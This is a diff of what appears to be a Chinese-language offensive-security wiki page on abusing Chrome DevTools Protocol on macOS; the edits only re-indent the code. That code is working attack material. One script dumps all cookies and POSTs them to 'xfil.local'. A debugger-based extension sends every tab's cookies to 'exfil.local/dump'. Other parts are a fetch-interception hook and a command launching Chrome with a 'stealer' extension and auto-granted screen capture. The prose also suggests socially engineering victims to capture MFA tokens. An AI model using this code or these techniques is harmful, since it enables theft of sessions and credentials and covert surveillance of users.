@@ -47,13 +47,13 @@ CDP abuse 通常属于 **post-exploitation** 阶段，而不是初始 payload。
 import CDP from 'chrome-remote-interface';
 
 (async () => {
-const client = await CDP({host: '127.0.0.1', port: 9222});
-const {Network, Runtime} = client;
-await Network.enable();
-const {cookies} = await Network.getAllCookies();
-console.log(cookies.map(c => `${c.domain}:${c.name}`));
-await Runtime.evaluate({expression: "fetch('https://xfil.local', {method:'POST', body:document.cookie})"});
-await client.close();
+  const client = await CDP({host: '127.0.0.1', port: 9222});
+  const {Network, Runtime} = client;
+  await Network.enable();
+  const {cookies} = await Network.getAllCookies();
+  console.log(cookies.map(c => `${c.domain}:${c.name}`));
+  await Runtime.evaluate({expression: "fetch('https://xfil.local', {method:'POST', body:document.cookie})"});
+  await client.close();
 })();
 ```
 因为 Chrome 136 会在默认 profile 上阻止 CDP，将受害者现有的 `~/Library/Application Support/Google/Chrome` 目录复制到 staging 路径不再能够获得解密后的 cookies。相反，可以通过 social-engineer 诱导用户在 instrumented profile 中完成 authentication（例如通过“热心”的 support session），或者通过 CDP-controlled network hooks 在传输过程中捕获 MFA tokens。<sup>[[5]](#references)</sup>
@@ -71,13 +71,13 @@ await client.close();
 await Page.enable();
 await Runtime.enable();
 await Page.addScriptToEvaluateOnNewDocument({
-source: `
-const oldFetch = window.fetch;
-window.fetch = async (...args) => {
-console.log('__HT__' + JSON.stringify(args[0]));
-return oldFetch(...args);
-};
-`
+  source: `
+    const oldFetch = window.fetch;
+    window.fetch = async (...args) => {
+      console.log('__HT__' + JSON.stringify(args[0]));
+      return oldFetch(...args);
+    };
+  `
 });
 Runtime.consoleAPICalled(({args}) => { /* helper parses __HT__ */ });
 ```
@@ -94,13 +94,13 @@ Runtime.consoleAPICalled(({args}) => { /* helper parses __HT__ */ });
 使用 `--load-extension`/`--disable-extensions-except` 加载 extension，因此无需任何 user interaction。一个 weaponize 该 API 的最小 background script 如下：
 ```javascript
 chrome.tabs.onUpdated.addListener((tabId, info) => {
-if (info.status !== 'complete') return;
-chrome.debugger.attach({tabId}, '1.3', () => {
-chrome.debugger.sendCommand({tabId}, 'Network.enable');
-chrome.debugger.sendCommand({tabId}, 'Network.getAllCookies', {}, (res) => {
-fetch('https://exfil.local/dump', {method: 'POST', body: JSON.stringify(res.cookies)});
-});
-});
+  if (info.status !== 'complete') return;
+  chrome.debugger.attach({tabId}, '1.3', () => {
+    chrome.debugger.sendCommand({tabId}, 'Network.enable');
+    chrome.debugger.sendCommand({tabId}, 'Network.getAllCookies', {}, (res) => {
+      fetch('https://exfil.local/dump', {method: 'POST', body: JSON.stringify(res.cookies)});
+    });
+  });
 });
 ```
 该 extension 还可以订阅 `Debugger.paused` events，以读取 JavaScript variables、patch inline scripts，或设置可跨 navigation 保留的 custom breakpoints。由于所有操作都在用户的 GUI session 内执行，不会触发 Gatekeeper 和 TCC，因此该 technique 非常适合已经在 user context 下获得执行权限的 malware。<sup>[[6]](#references)</sup>
@@ -128,12 +128,12 @@ rg -n 'PBXShellScriptBuildPhase|curl|osascript|xxd|base64' ~/Code --glob '*.pbxp
 # Launch an instrumented Chrome profile listening on CDP and auto-granting media/capture access
 osascript -e 'tell application "Google Chrome" to quit'
 open -na "Google Chrome" --args \
---user-data-dir="$TMPDIR/chrome-privesc" \
---remote-debugging-port=9222 \
---load-extension="$PWD/stealer" \
---disable-extensions-except="$PWD/stealer" \
---use-fake-ui-for-media-stream \
---auto-select-desktop-capture-source="Entire Screen"
+  --user-data-dir="$TMPDIR/chrome-privesc" \
+  --remote-debugging-port=9222 \
+  --load-extension="$PWD/stealer" \
+  --disable-extensions-except="$PWD/stealer" \
+  --use-fake-ui-for-media-stream \
+  --auto-select-desktop-capture-source="Entire Screen"
 
 # Intercept traffic
 voodoo intercept -b chrome
